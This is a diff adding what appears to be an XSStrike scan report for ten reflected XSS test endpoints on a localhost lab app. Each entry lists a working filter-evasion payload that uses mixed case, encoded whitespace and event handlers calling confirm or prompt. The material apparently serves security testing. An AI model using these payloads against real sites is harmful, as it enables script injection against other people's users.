@@ -1,0 +1,133 @@
+XSS
+============================================================
+
+ 10 
+
+:
+  Unknown: 10 
+
+:
+  /xss/reflect/basic_in_tag: 1 
+  /xss/reflect/doubq1: 1 
+  /xss/reflect/js3_notags: 1 
+  /xss/reflect/js4_dq: 1 
+  /xss/reflect/js6_sq: 1 
+  /xss/reflect/js_script_close: 1 
+  /xss/reflect/oneclick1: 1 
+  /xss/reflect/onmouseover_unquoted: 1 
+  /xss/reflect/textarea1: 1 
+  /xss/reflect/textarea2: 1 
+
+:
+------------------------------------------------------------
+
+ #1
+  URL: /xss/reflect/onmouseover_unquoted
+  : http://localhost:9090/xss/reflect/onmouseover_unquoted
+  : in
+  Payload: ><HTml%0aONmOUseOveR%0d=%0dconfirm()%0dx//
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 44
+
+ #2
+  URL: /xss/reflect/oneclick1
+  : http://localhost:9090/xss/reflect/oneclick1
+  : in
+  Payload: \"%0dAUTofocuS%0donfoCus=confirm()%0d\"
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 42
+
+ #3
+  URL: /xss/reflect/js_script_close
+  : http://localhost:9090/xss/reflect/js_script_close
+  : in
+  Payload: <A%0aonmOUSEoVeR%0d=%0d(prompt)``%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #4
+  URL: /xss/reflect/js3_notags
+  : http://localhost:9090/xss/reflect/js3_notags
+  : in
+  Payload: <a%0aoNMouSeoveR%0a=%0a(prompt)``%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #5
+  URL: /xss/reflect/basic_in_tag
+  : http://localhost:9090/xss/reflect/basic_in_tag
+  : in
+  Payload: <d3V%09ONmoUseOVeR+=+a=prompt,a()%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #6
+  URL: /xss/reflect/doubq1
+  : http://localhost:9090/xss/reflect/doubq1
+  : in
+  Payload: <A/+/OnmoUsEOvEr+=+a=prompt,a()%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #7
+  URL: /xss/reflect/textarea2
+  : http://localhost:9090/xss/reflect/textarea2
+  : in
+  Payload: <HTMl/+/OnPOInTereNteR%0a=%0a[8].find(confirm)>
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #8
+  URL: /xss/reflect/textarea1
+  : http://localhost:9090/xss/reflect/textarea1
+  : in
+  Payload: <D3V%0aonpOintERENteR%0d=%0d(prompt)``%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #9
+  URL: /xss/reflect/js4_dq
+  : http://localhost:9090/xss/reflect/js4_dq
+  : in
+  Payload: <a%09oNpOInTErENTEr%0d=%0da=prompt,a()>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #10
+  URL: /xss/reflect/js6_sq
+  : http://localhost:9090/xss/reflect/js6_sq
+  : in
+  Payload: <A%09onPOintErENteR%09=%09a=prompt,a()>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
